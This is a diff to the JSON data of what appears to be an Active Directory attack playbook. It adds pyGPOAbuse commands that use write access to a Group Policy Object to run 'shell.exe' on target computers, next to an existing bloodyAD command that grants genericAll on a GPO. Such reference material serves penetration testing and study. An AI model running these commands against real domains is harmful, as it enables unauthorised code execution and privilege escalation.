@@ -3340,12 +3340,16 @@
       {
        "lang": "cmd",
        "code": "bloodyAD --host <DOMAIN_CONTROLLER_IP> -d <DOMAIN> -u <USER> -p <PASSWORD> add genericAll '<GPO_NAME>' '<USER>'"
+      },
+      {
+       "lang": "bash",
+       "code": "# Linux alternative: write the same computer task from Kali, no Windows host needed\npygpoabuse <DOMAIN>/<USERNAME>:<PASSWORD> -gpo '<GPO_NAME>' -command 'cmd.exe /c C:\\temp\\shell.exe'\npygpoabuse <DOMAIN>/<USERNAME>:<PASSWORD> -gpo '<GPO_NAME>' -command 'cmd.exe /c C:\\temp\\shell.exe' -dc-ip <DOMAIN_CONTROLLER_IP>"
       }
      ],
      "outputs": [],
      "fields": {
       "purpose": "use control of a Group Policy Object to run a command on a privileged computer.",
-      "prereqs": "write access to a GPO linked to an OU containing the target; SharpGPOAbuse or BloodyAD.",
+      "prereqs": "write access to a GPO linked to an OU containing the target; SharpGPOAbuse, BloodyAD or pyGPOAbuse (Linux).",
       "lookFor": "a GPO you can edit and a computer that applies it.",
       "decision": "the task is created → wait for policy refresh or trigger it. No GPO rights → continue with DCSync or credential reuse.",
       "next": "check for DCSync rights.",
@@ -3740,5 +3744,5 @@
   }
  ],
  "stepCount": 88,
- "commandCount": 119
+ "commandCount": 120
 }
